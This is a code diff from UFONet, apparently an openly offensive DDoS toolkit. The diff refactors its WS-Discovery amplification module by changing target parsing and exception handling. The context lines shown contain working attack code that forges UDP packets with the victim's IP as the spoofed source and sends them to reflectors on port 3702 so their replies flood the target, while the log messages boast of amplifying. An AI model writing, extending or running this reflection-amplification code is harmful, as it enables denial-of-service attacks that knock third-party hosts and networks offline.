@@ -9,6 +9,7 @@ You should have received a copy of the GNU General Public License along
 with UFONet; if not, write to the Free Software Foundation, Inc., 51
 Franklin St, Fifth Floor, Boston, MA  02110-1301  USA
 """
+from core._target import target_host_port
 import sys, random, socket, uuid
 from urllib.parse import urlparse
 try:
@@ -57,21 +58,18 @@ def sonarize(ip, rounds):
                     packet = IP(dst=r, src=ip) / UDP(sport=sport, dport=3702) / Raw(load=soap)
                     send(packet, verbose=0)
                     print("[Info] [AI] [SONAR] Pinged 'sonar' ["+str(n)+"] IS INTERACTING WITH ["+r+"] -> [AMPLIFYING!]")
-                except:
+                except Exception:
                     print("[Info] [AI] [SONAR] Pinged 'sonar' ["+str(n)+"] FAILED to reach ["+r+"] -> [PASSING!]")
-    except:
+    except Exception:
         print("[Error] [AI] [SONAR] Failing to engage... -> Is still target online? -> [Checking!]")
 
 class WSDISCO(object):
     def attacking(self, target, rounds):
         print("[Info] [AI] WS-Discovery Amplification (SONAR) is ready to fire: [", rounds, "sonars ]")
-        if target.startswith('http://'):
-            target = target.replace('http://','')
-        elif target.startswith('https://'):
-            target = target.replace('https://','')
+        target = target_host_port(target)[0]
         try:
             ip = socket.gethostbyname(target)
-        except:
+        except Exception:
             try:
                 import dns.resolver
                 r = dns.resolver.Resolver()
@@ -80,7 +78,7 @@ class WSDISCO(object):
                 a = r.resolve(url.netloc, "A")
                 for rd in a:
                     ip = str(rd)
-            except:
+            except Exception:
                 ip = target
         if ip == "127.0.0.1" or ip == "localhost":
             print("[Info] [AI] [SONAR] Sending message '1/0 %====D 2 Ur ;-0' to 'localhost' -> [OK!]\n")
